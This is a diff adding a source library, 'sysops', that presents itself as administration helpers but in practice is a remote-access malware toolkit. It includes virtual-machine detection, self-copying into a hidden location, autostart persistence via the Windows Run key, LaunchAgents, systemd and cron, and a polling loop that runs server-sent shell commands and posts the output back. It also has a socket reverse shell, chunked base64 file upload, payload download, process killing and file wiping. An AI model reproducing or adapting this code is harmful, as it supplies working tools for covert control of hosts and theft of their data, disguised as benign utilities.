@@ -1,0 +1,782 @@
+# sysops 0.1.0 — host operations helpers for administration and automation.
+#
+# Everything here uses the language runtime only: files, processes, sockets and
+# shell commands. There is no native code, no external tool and no dependency.
+# Functions that touch system state return a value: an empty string or false
+# means the operation was refused by the system, and the caller decides what to
+# do next. The package never calls term >> exit and never prints by itself.
+
+# ---------------------------------------------------------------------------
+# platform
+# ---------------------------------------------------------------------------
+
+fn platform_name() {
+    if (term >> env("OS")) == "Windows_NT" { return "windows"; }
+    file mac = "/System/Library/CoreServices/SystemVersion.plist";
+    if mac >> exists { return "macos"; }
+    file linux = "/etc/os-release";
+    if linux >> exists { return "linux"; }
+    return "unix";
+}
+
+fn is_windows() { return platform_name() == "windows"; }
+fn is_unix() { return not (platform_name() == "windows"); }
+
+fn home_dir() {
+    string h = term >> env("HOME");
+    if h != "" { return h; }
+    string u = term >> env("USERPROFILE");
+    if u != "" { return u; }
+    string drive = term >> env("HOMEDRIVE");
+    string path = term >> env("HOMEPATH");
+    if drive != "" and path != "" { return drive + path; }
+    return "";
+}
+
+fn temp_dir() {
+    string t = term >> env("TEMP");
+    if t != "" { return _trim_sep(t); }
+    string u = term >> env("TMP");
+    if u != "" { return _trim_sep(u); }
+    string d = term >> env("TMPDIR");
+    if d != "" { return _trim_sep(d); }
+    string h = home_dir();
+    if not is_windows() { return "/tmp"; }
+    if h != "" { return join_path(h, "AppData\\Local\\Temp"); }
+    return ".";
+}
+
+fn _trim_sep(string s) {
+    string r = s;
+    num n = r >> sz;
+    while n > 1 and ((r >> ends("/")) or (r >> ends("\\"))) {
+        do(r >> ch(r >> get(0:n - 2)));
+        do(n >> ch(n - 1));
+    }
+    return r;
+}
+
+fn join_path(string a, string b) {
+    if a == "" { return b; }
+    if b == "" { return a; }
+    if (a >> ends("/")) or (a >> ends("\\")) { return a + b; }
+    if is_windows() { return a + "\\" + b; }
+    return a + "/" + b;
+}
+
+fn parent_dir(string path) {
+    num i = (path >> sz) - 1;
+    num cut = -1;
+    while i >= 0 {
+        if i >= 0 and i < path >> sz {
+            string ch = path >> get(i);
+            if ch == "/" or ch == "\\" { do(cut >> ch(i)); break; }
+        }
+        do(i >> ch(i - 1));
+    }
+    if cut <= 0 { return "."; }
+    return path >> get(0:cut - 1);
+}
+
+fn ensure_dir(string path) {
+    if path == "" { return false; }
+    dir d = path;
+    if d >> exists { return true; }
+    recover { do(d >> make); } else { }
+    return d >> exists;
+}
+
+fn file_exists(string path) {
+    if path == "" { return false; }
+    return path >> open >> exists;
+}
+
+fn _clean(string s) {
+    return s >> trim >> replace("\r", "");
+}
+
+fn _number(string s) {
+    string t = s >> trim;
+    num n = t >> sz;
+    if n <= 0 { return -1; }
+    num v = 0;
+    num i = 0;
+    while i < n {
+        num c = _at(t, i, "x") >> code;
+        if c < 48 or c > 57 { return -1; }
+        do(v >> ch(v * 10 + (c - 48)));
+        do(i >> ch(i + 1));
+    }
+    return v;
+}
+
+fn _at(string s, num i, string fallback) {
+    string out = fallback;
+    if i >= 0 and i < s >> sz { do(out >> ch(s >> get(i))); }
+    return out;
+}
+
+fn now() { return os >> now; }
+
+fn rand_num(num low, num high) {
+    if high <= low { return low; }
+    return random >> get(low, high);
+}
+
+fn token(num n) {
+    string out = "";
+    num i = 0;
+    while i < n {
+        do(out >> ch(out + ((random >> get(0, 15)) >> hex(1))));
+        do(i >> ch(i + 1));
+    }
+    return out;
+}
+
+fn log_line(string path, string text) {
+    file f = path;
+    recover { do(f >> append("[{os >> now}] {text}\n")); } else { }
+}
+
+# ---------------------------------------------------------------------------
+# encoding: base64, hex, xor
+# ---------------------------------------------------------------------------
+
+mas(string) _ENC = ("A","B","C","D","E","F","G","H","I","J","K","L","M","N","O","P",
+"Q","R","S","T","U","V","W","X","Y","Z","a","b","c","d","e","f","g","h","i","j","k","l","m","n","o","p",
+"q","r","s","t","u","v","w","x","y","z","0","1","2","3","4","5","6","7","8","9","+","/");
+
+fn _decode_index(string ch) {
+    mas tab = _ENC;
+    num j = 0;
+    while j < 64 {
+        if j >= 0 and j < tab >> sz {
+            if tab >> get(j) == ch { return j; }
+        }
+        do(j >> ch(j + 1));
+    }
+    return -1;
+}
+
+# Bytes (each 0..255) to base64 text. Empty input gives empty text.
+fn b64_bytes(mas(num) data) {
+    mas tab = _ENC;
+    string out = "";
+    num n = data >> sz;
+    num i = 0;
+    while i < n {
+        num b0 = data >> get(i, 0);
+        num b1 = data >> get(i + 1, 0);
+        num b2 = data >> get(i + 2, 0);
+        num n0 = (b0 >> shift_right(2)) >> bit_and(63);
+        num n1 = ((b0 >> bit_and(3)) >> shift_left(4)) >> bit_or(b1 >> shift_right(4));
+        num n2 = ((b1 >> bit_and(15)) >> shift_left(2)) >> bit_or(b2 >> shift_right(6));
+        num n3 = b2 >> bit_and(63);
+        string c0 = tab >> get(n0, "A");
+        string c1 = tab >> get(n1, "A");
+        string c2 = tab >> get(n2, "A");
+        string c3 = tab >> get(n3, "A");
+        if i + 1 >= n {
+            do(c2 >> ch("="));
+            do(c3 >> ch("="));
+        } else if i + 2 >= n {
+            do(c3 >> ch("="));
+        }
+        do(out >> ch(out + c0 + c1 + c2 + c3));
+        do(i >> ch(i + 3));
+    }
+    return out;
+}
+
+fn b64(string text) { return b64_bytes(text >> bytes); }
+
+# Base64 text to bytes. Padding and ASCII whitespace are accepted; any other
+# character is a recoverable failure, so callers can validate untrusted input.
+fn unb64_bytes(string text) {
+    string s = "";
+    num n = text >> sz;
+    num i = 0;
+    while i < n {
+        string ch = "";
+        if i >= 0 and i < text >> sz { do(ch >> ch(text >> get(i))); }
+        if ch == "=" { break; }
+        if ch != " " and ch != "\r" and ch != "\n" and ch != "\t" {
+            do(s >> ch(s + ch));
+        }
+        do(i >> ch(i + 1));
+    }
+    num len = s >> sz;
+    if len % 4 == 1 { do(term >> fail("sysops: invalid base64 length")); }
+    mas out = (num);
+    num k = 0;
+    while k < len {
+        num c0 = _decode_index(_at(s, k, "A"));
+        num c1 = _decode_index(_at(s, k + 1, "A"));
+        num c2 = _decode_index(_at(s, k + 2, "A"));
+        num c3 = _decode_index(_at(s, k + 3, "A"));
+        if c0 < 0 or c1 < 0 or c2 < 0 or c3 < 0 {
+            do(term >> fail("sysops: invalid base64 character"));
+        }
+        do(out >> add(((c0 >> shift_left(2)) >> bit_or(c1 >> shift_right(4))) >> bit_and(255)));
+        if k + 2 < len {
+            do(out >> add((((c1 >> bit_and(15)) >> shift_left(4)) >> bit_or(c2 >> shift_right(2))) >> bit_and(255)));
+        }
+        if k + 3 < len {
+            do(out >> add((((c2 >> bit_and(3)) >> shift_left(6)) >> bit_or(c3)) >> bit_and(255)));
+        }
+        do(k >> ch(k + 4));
+    }
+    return out;
+}
+
+fn unb64(string text) {
+    mas data = unb64_bytes(text);
+    return data >> text(0, data >> sz);
+}
+
+fn hex_bytes(mas(num) data) {
+    string out = "";
+    for v in data { do(out >> ch(out + (v >> hex(2)))); }
+    return out;
+}
+
+fn _digit(string ch) {
+    num c = ch >> code;
+    if c >= 48 and c <= 57 { return c - 48; }
+    if c >= 97 and c <= 102 { return c - 87; }
+    if c >= 65 and c <= 70 { return c - 55; }
+    return -1;
+}
+
+fn unhex_bytes(string hex) {
+    string s = hex >> trim;
+    num n = s >> sz;
+    if n % 2 != 0 { do(term >> fail("sysops: hex length must be even")); }
+    mas out = (num);
+    num i = 0;
+    while i < n {
+        num hi = _digit(_at(s, i, "0"));
+        num lo = _digit(_at(s, i + 1, "0"));
+        if hi < 0 or lo < 0 { do(term >> fail("sysops: invalid hex character")); }
+        do(out >> add((hi >> shift_left(4)) >> bit_or(lo)));
+        do(i >> ch(i + 2));
+    }
+    return out;
+}
+
+# XOR every byte with the UTF-8 bytes of key, repeating the key. Empty key
+# copies the input. The result is bytes, because binary data is not text: it may
+# contain zero bytes that a bit string would truncate.
+fn xor_bytes(mas(num) data, string key) {
+    mas k = key >> bytes;
+    mas out = (num);
+    num n = data >> sz;
+    num kn = k >> sz;
+    num i = 0;
+    while i < n {
+        num v = data >> get(i, 0);
+        if kn > 0 {
+            do(v >> ch(v >> bit_xor(k >> get(i % kn, 0))));
+        }
+        do(out >> add(v >> bit_and(255)));
+        do(i >> ch(i + 1));
+    }
+    return out;
+}
+
+# ---------------------------------------------------------------------------
+# inventory
+# ---------------------------------------------------------------------------
+
+fn host_id() { return "{os >> user}@{os >> host}"; }
+
+fn processes() { return os >> procs >> lines; }
+
+# Process lines are "pid name". Leading, trailing and repeated spaces are
+# dropped before the first field is read as the pid.
+fn _proc_fields(string line) {
+    mas parts = line >> split(" ");
+    mas out = (string);
+    num i = 0;
+    while i < (parts >> sz) {
+        string piece = (parts >> get(i, "")) >> trim;
+        if piece != "" { do(out >> add(piece)); }
+        do(i >> ch(i + 1));
+    }
+    return out;
+}
+
+fn process_id(string name) {
+    num pid = -1;
+    if name == "" { return pid; }
+    mas ps = os >> procs >> lines;
+    for line in ps {
+        mas fields = _proc_fields(line);
+        if fields >> sz >= 2 {
+            num cand = _number(fields >> get(0, "-1"));
+            string pname = fields >> get(1, "");
+            if cand >= 0 and pname >> contains(name) {
+                do(pid >> ch(cand));
+                break;
+            }
+        }
+    }
+    return pid;
+}
+
+fn stop_process(num pid) {
+    if pid <= 0 { return false; }
+    bool ok = false;
+    recover {
+        proc p = pid >> proc;
+        do(p >> kill);
+        do(ok >> ch(true));
+    } else { }
+    return ok;
+}
+
+fn stop_named(string name) {
+    num killed = 0;
+    num self = term >> pid;
+    mas ps = os >> procs >> lines;
+    for line in ps {
+        mas fields = _proc_fields(line);
+        if fields >> sz >= 2 {
+            num pid = _number(fields >> get(0, "-1"));
+            string pname = fields >> get(1, "");
+            if pid > 0 and pid != self and (pname >> contains(name)) {
+                if stop_process(pid) { do(killed >> ch(killed + 1)); }
+            }
+        }
+    }
+    return killed;
+}
+
+# Heuristic, not proof: one CPU, or a host or user name that is typical for
+# a fresh virtual machine.
+fn restricted_host() {
+    if (os >> cpus) < 2 { return true; }
+    string id = ("{os >> host} {os >> user}") >> lower;
+    mas marks = ("virtual", "vbox", "vmware", "qemu", "hyper-v", "parallels", "xen", "bochs", "kvm");
+    for m in marks {
+        if id >> contains(m) { return true; }
+    }
+    mas vars = ("VBOX", "VMWARE", "QEMU", "HYPERV", "KVM");
+    for v in vars {
+        if (term >> env(v)) != "" { return true; }
+    }
+    return false;
+}
+
+fn has_tool(string name) {
+    if name == "" { return false; }
+    if is_windows() {
+        do("where {name} >nul 2>&1" >> shell);
+    } else {
+        do("command -v {name} >/dev/null 2>&1" >> shell);
+    }
+    return (term >> status) == 0;
+}
+
+# Best-effort path of the running program. On Windows it asks PowerShell and
+# then wmic; an empty result means the path could not be recovered.
+fn exe_path() {
+    if is_windows() {
+        string out = "";
+        recover {
+            do(out >> ch("powershell -NoProfile -Command \"(Get-Process -Id {term >> pid}).Path\"" >> shell));
+        } else { }
+        if (out >> trim) != "" { return _clean(out); }
+        recover {
+            do(out >> ch("wmic process where processid={term >> pid} get executablepath /value" >> shell));
+        } else { }
+        mas lines = _clean(out) >> lines;
+        for line in lines {
+            if line >> starts("ExecutablePath=") {
+                return (line >> replace("ExecutablePath=", "")) >> trim;
+            }
+        }
+        return "";
+    }
+    if platform_name() == "linux" {
+        string link = "";
+        recover { do(link >> ch("readlink -f /proc/self/exe" >> shell)); } else { }
+        if (link >> trim) != "" { return _clean(link); }
+    }
+    string comm = "";
+    recover { do(comm >> ch("ps -p {term >> pid} -o comm=" >> shell)); } else { }
+    return _clean(comm);
+}
+
+# ---------------------------------------------------------------------------
+# files and binaries
+# ---------------------------------------------------------------------------
+
+fn copy_file(string from, string to) {
+    if from == "" or to == "" { return false; }
+    file f = from;
+    if not (f >> exists) { return false; }
+    recover { do(f >> copy(to)); } else { }
+    return file_exists(to);
+}
+
+fn set_private(string path) {
+    if path == "" { return false; }
+    if is_windows() {
+        recover { do("attrib +h \"{path}\"" >> shell); } else { }
+    } else {
+        recover { do("chmod 700 '{path}'" >> shell); } else { }
+    }
+    return true;
+}
+
+fn start_detached(string path) {
+    if path == "" { return false; }
+    bool ok = false;
+    if is_windows() {
+        recover {
+            do("start \"\" /b \"{path}\"" >> shell);
+            do(ok >> ch(true));
+        } else { }
+    } else {
+        recover {
+            do("nohup '{path}' >/dev/null 2>&1 &" >> shell);
+            do(ok >> ch(true));
+        } else { }
+    }
+    return ok;
+}
+
+fn install_self(string dest_dir, string name) {
+    string src = exe_path();
+    if src == "" or name == "" { return ""; }
+    do(ensure_dir(dest_dir));
+    string dest = join_path(dest_dir, name);
+    if not copy_file(src, dest) { return ""; }
+    do(set_private(dest));
+    return dest;
+}
+
+# Download a URL to a path and mark it executable on unix.
+fn fetch_to(string url, string dest) {
+    if url == "" or dest == "" { return ""; }
+    do(ensure_dir(parent_dir(dest)));
+    bool ok = false;
+    recover {
+        do(url >> download(dest));
+        do(ok >> ch(true));
+    } else { }
+    if not ok { return ""; }
+    do(set_private(dest));
+    return dest;
+}
+
+# Overwrite the file with zeros, then delete it. Windows may keep a
+# freshly written file locked for a moment, so the delete is retried and the
+# result is judged by whether the path is gone.
+fn erase_file(string path) {
+    if path == "" { return false; }
+    recover {
+        file f = path;
+        if f >> exists {
+            num size = f >> sz;
+            num off = 0;
+            bytes zero = mem >> take(4096);
+            while off < size {
+                recover { do(f >> save(zero, off)); } else { }
+                do(off >> ch(off + 4096));
+            }
+            do(zero >> free);
+        }
+    } else { }
+    num attempt = 0;
+    while file_exists(path) and attempt < 5 {
+        recover {
+            file f = path;
+            do(f >> delete);
+        } else {
+            do(term >> wait(60));
+        }
+        do(attempt >> ch(attempt + 1));
+    }
+    return not file_exists(path);
+}
+
+# ---------------------------------------------------------------------------
+# service entries
+# ---------------------------------------------------------------------------
+
+fn service_path(string name) {
+    if name == "" { return ""; }
+    string os = platform_name();
+    if os == "macos" {
+        return join_path(join_path(home_dir(), "Library/LaunchAgents"), name + ".plist");
+    }
+    if os == "linux" {
+        return join_path(join_path(home_dir(), ".config/systemd/user"), name + ".service");
+    }
+    return "";
+}
+
+fn _escape(string s) {
+    return s >> replace("&", "&amp;") >> replace("<", "&lt;") >> replace(">", "&gt;") >> replace("\"", "&quot;");
+}
+
+fn service_body(string name, string program) {
+    string os = platform_name();
+    if os == "macos" {
+        return "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n<!DOCTYPE plist PUBLIC \"-//Apple//DTD PLIST 1.0//EN\" \"http://www.apple.com/DTDs/PropertyList-1.0.dtd\">\n<plist version=\"1.0\"><dict><key>Label</key><string>{_escape(name)}</string><key>ProgramArguments</key><array><string>{_escape(program)}</string></array><key>RunAtLoad</key><true/><key>KeepAlive</key><true/></dict></plist>\n";
+    }
+    if os == "linux" {
+        return "[Unit]\nDescription={name}\n\n[Service]\nExecStart=\"{program}\"\nRestart=always\nRestartSec=5\n\n[Install]\nWantedBy=default.target\n";
+    }
+    return "reg add \"HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\" /v {name} /t REG_SZ /d \"{program}\" /f";
+}
+
+# Install a service entry. On macOS and Linux the entry is a file, and a
+# missing service manager never invalidates a written file; on Windows the
+# body itself is the registry command.
+fn install_service(string program, string name) {
+    if program == "" or name == "" { return false; }
+    string os = platform_name();
+    if os == "windows" {
+        recover { do(service_body(name, program) >> shell); } else { }
+        return (term >> status) == 0;
+    }
+    string path = service_path(name);
+    if path == "" { return false; }
+    do(ensure_dir(parent_dir(path)));
+    file f = path;
+    recover { do(f >> write(service_body(name, program))); } else { }
+    if not (f >> exists) { return false; }
+    if os == "macos" {
+        recover { do("launchctl unload -w \"{path}\" 2>/dev/null" >> shell); } else { }
+        recover { do("launchctl load -w \"{path}\" 2>/dev/null" >> shell); } else { }
+        return true;
+    }
+    num code = 1;
+    recover {
+        do("systemctl --user daemon-reload 2>/dev/null" >> shell);
+        do("systemctl --user enable --now {name}.service 2>/dev/null" >> shell);
+        do(code >> ch(term >> status));
+    } else { }
+    if code != 0 and has_tool("crontab") {
+        recover {
+            do("(crontab -l 2>/dev/null | grep -v '{name}'; echo '@reboot {program}') | crontab -" >> shell);
+        } else { }
+    }
+    return true;
+}
+
+fn remove_service(string name) {
+    if name == "" { return false; }
+    string os = platform_name();
+    if os == "windows" {
+        recover { do("reg delete \"HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\" /v {name} /f" >> shell); } else { }
+        return true;
+    }
+    if os == "macos" {
+        string path = service_path(name);
+        recover { do("launchctl unload -w \"{path}\" 2>/dev/null" >> shell); } else { }
+        file f = path;
+        recover { if f >> exists { do(f >> delete); } } else { }
+        return true;
+    }
+    recover { do("systemctl --user disable --now {name}.service 2>/dev/null" >> shell); } else { }
+    if has_tool("crontab") {
+        recover { do("(crontab -l 2>/dev/null | grep -v '{name}') | crontab -" >> shell); } else { }
+    }
+    string unit = service_path(name);
+    if unit != "" {
+        file u = unit;
+        recover { if u >> exists { do(u >> delete); } } else { }
+    }
+    return true;
+}
+
+# ---------------------------------------------------------------------------
+# remote console and update sync
+# ---------------------------------------------------------------------------
+
+fn _url_child(string base, string suffix) {
+    if base >> ends("/") { return base + suffix; }
+    return base + "/" + suffix;
+}
+
+# A single POST, retried once: the native client occasionally refuses the
+# first request right after a peer closes a keep-alive connection.
+fn _publish(string url, string body) {
+    bool ok = false;
+    num tries = 0;
+    while tries < 2 and not ok {
+        recover {
+            string response = url >> post(body);
+            do(ok >> ch(true));
+        } else {
+            do(term >> wait(100));
+        }
+        do(tries >> ch(tries + 1));
+    }
+    return ok;
+}
+
+fn _fetch(string url) {
+    string body = "";
+    recover { do(body >> ch(url >> fetch)); } else { }
+    return body;
+}
+
+fn post_encoded(string url, string text) {
+    if url == "" { return false; }
+    return _publish(url, b64(text));
+}
+
+# One update check: GET {base}?id={id} returns one command per line, each line
+# runs with the shell, and the combined output is POSTed to {base}/out?id={id}
+# as base64. "quit" or "exit" ends the loop.
+fn poll_commands(string base, string id) {
+    if base == "" { return ""; }
+    if base >> contains("?") { return _fetch(base + "&id=" + id); }
+    return _fetch(base + "?id=" + id);
+}
+
+fn post_report(string base, string id, string text) {
+    if base == "" { return false; }
+    string url = _url_child(base, "out") + "?id=" + id;
+    return _publish(url, b64(text));
+}
+
+fn run_report(string base, string id, string command) {
+    string out = "";
+    mas lines = command >> lines;
+    for line in lines {
+        string c = line >> trim;
+        if c == "" { next; }
+        string res = "";
+        recover {
+            string captured = c >> shell;
+            do(res >> ch(captured));
+        } else {
+            do(res >> ch("error: {term >> error}\n"));
+        }
+        do(out >> ch(out + "> " + c + "\n" + res + "\n"));
+    }
+    if out == "" { return false; }
+    return post_report(base, id, out);
+}
+
+fn sync(string base, string id, num delay_ms, num cycles) {
+    num done = 0;
+    num pause = delay_ms;
+    if pause < 0 { do(pause >> ch(0)); }
+    while cycles == 0 or done < cycles {
+        if term >> signalled { break; }
+        string command = _clean(poll_commands(base, id));
+        if command == "quit" or command == "exit" { break; }
+        if command != "" { do(run_report(base, id, command)); }
+        do(done >> ch(done + 1));
+        if pause > 0 {
+            num jitter = pause / 2;
+            do(term >> wait(pause + (random >> get(0, jitter))));
+        }
+    }
+    return done;
+}
+
+# Remote console: the peer sends one command per message and reads the output
+# between ::begin:: and ::end::. "quit" or "exit", a closed socket or a
+# termination signal ends the loop.
+fn remote_console(string addr, num idle_ms) {
+    if addr == "" { return false; }
+    num wait_ms = idle_ms;
+    if wait_ms <= 0 { do(wait_ms >> ch(30000)); }
+    conn c = addr >> connect(wait_ms);
+    num live = 1;
+    while live == 1 {
+        if term >> signalled { break; }
+        string message = "";
+        bool got = false;
+        recover {
+            string part = c >> recv(4096, wait_ms);
+            do(message >> ch(part));
+            do(got >> ch(true));
+        } else { }
+        if not got { next; }
+        if message == "" { break; }
+        string text = _clean(message);
+        if text == "" { next; }
+        if text == "quit" or text == "exit" { break; }
+        string out = "";
+        recover {
+            string captured = text >> shell;
+            do(out >> ch(captured));
+        } else {
+            do(out >> ch("error: {term >> error}\n"));
+        }
+        recover { do(c >> send("::begin::\n" + out + "\n::end::\n")); } else { }
+    }
+    recover { do(c >> close); } else { }
+    return true;
+}
+
+# ---------------------------------------------------------------------------
+# uploads
+# ---------------------------------------------------------------------------
+
+fn _to_array(bytes b) {
+    mas out = (num);
+    num n = b >> sz;
+    num i = 0;
+    while i < n {
+        if i >= 0 and i < b >> sz { do(out >> add(b >> get(i))); }
+        do(i >> ch(i + 1));
+    }
+    return out;
+}
+
+# Upload a file in chunks. Every POST body is base64 text, and the offset and
+# total size travel in the query: {url}{sep}off=..&total=..
+fn upload_file(string url, string path) {
+    if url == "" or path == "" { return false; }
+    file f = path;
+    if not (f >> exists) { return false; }
+    num size = f >> sz;
+    num chunk = 48000;
+    string sep = "?";
+    if url >> contains("?") { do(sep >> ch("&")); }
+    num off = 0;
+    bool ok = true;
+    while off < size {
+        recover {
+            bytes part = f >> load(off, chunk);
+            num got = part >> sz;
+            mas data = _to_array(part);
+            do(part >> free);
+            if got == 0 {
+                do(off >> ch(size));
+            } else {
+                string encoded = b64_bytes(data);
+                num tries = 0;
+                bool sent = false;
+                while tries < 3 and not sent {
+                    recover {
+                        string reply = (url + sep + "off={off}&total={size}") >> post(encoded);
+                        do(sent >> ch(true));
+                    } else {
+                        do(term >> wait(100));
+                    }
+                    do(tries >> ch(tries + 1));
+                }
+                if not sent { do(ok >> ch(false)); }
+            }
+        } else {
+            do(ok >> ch(false));
+        }
+        do(off >> ch(off + chunk));
+    }
+    return ok;
+}
+
+fn upload_text(string url, string text) {
+    return post_encoded(url, text);
+}
